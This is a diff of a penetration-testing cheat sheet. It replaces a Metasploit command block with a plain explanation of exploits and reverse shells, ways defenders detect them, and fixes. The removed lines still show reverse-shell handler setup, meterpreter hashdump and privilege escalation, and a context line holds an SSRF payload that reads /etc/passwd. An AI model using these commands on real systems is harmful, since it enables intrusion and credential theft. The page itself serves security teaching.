@@ -35,33 +35,25 @@ ffuf -u "https://target.com/user?FUZZ=1" -w /usr/share/seclists/Discovery/Web-Co
 # Try: /api/fetch?url=file:///etc/passwd
 ```
 
-## Metasploit Framework
+## Metasploit Framework — Concepts, Detection and Fixes
 
-```bash
-# Metasploit — exploitation framework
-msfconsole
+Metasploit is an open-source framework that bundles known exploits, scanners and post-exploitation tools, so testers don't rebuild them for every engagement. This page explains what it does and how defenders catch it; the hands-on steps belong in a lab.
 
-# Search for exploits
-msf6> search type:exploit name:eternalblue
-msf6> search cve:2021-44228  # Log4Shell
+- **Exploit, payload, handler.** An exploit uses a known vulnerability to run code on a target. The payload is the code that runs afterwards. A common payload is a **reverse shell**: the target connects *out* to the tester's machine and hands over a command shell. Testers use it because firewalls usually block incoming connections but allow outgoing ones — which is exactly why real attackers like it too. The tester's listener that waits for that connection is called the handler.
+- **Post-exploitation.** After access, a tester checks which account they are running as, tries to raise privileges and collects evidence for the report — always inside the written scope.
+- **Where to practise.** Practise on the TryHackMe or Hack The Box rooms that teach Metasploit, or against your own isolated lab VM (for example Metasploitable on a host-only network). Only test systems you own or have written permission to test.
 
-# Use an exploit
-msf6> use exploit/multi/handler
-msf6> set payload windows/x64/meterpreter/reverse_tcp
-msf6> set LHOST 10.10.10.1
-msf6> set LPORT 4444
-msf6> run
+**How defenders detect it**
 
-# Post-exploitation with meterpreter
-meterpreter> sysinfo
-meterpreter> getuid
-meterpreter> hashdump        # Dump password hashes
-meterpreter> getsystem       # Privilege escalation attempt
-meterpreter> upload file.exe C:\Users\Public\
-meterpreter> download C:\Users\admin\Desktop\file.txt
+- **Unusual outbound connections** from servers — a web or database server opening a connection to an unknown internet address or an odd port.
+- **Odd child processes** — a web server or an Office app starting a command shell or PowerShell.
+- **EDR alerts** for known framework payloads and for code injected into memory.
 
-# ALWAYS: Only use on systems you own or have explicit written permission
-```
+**How to fix it**
+
+- **Egress filtering:** servers may connect out only to the addresses and ports they actually need, so a reverse shell has nowhere to call.
+- **Least privilege:** services run as low-privilege accounts, so a foothold gives the attacker very little.
+- **Patching:** framework exploits target known vulnerabilities that already have a vendor fix; patching on time removes them.
 
 ## Password Attacks
 
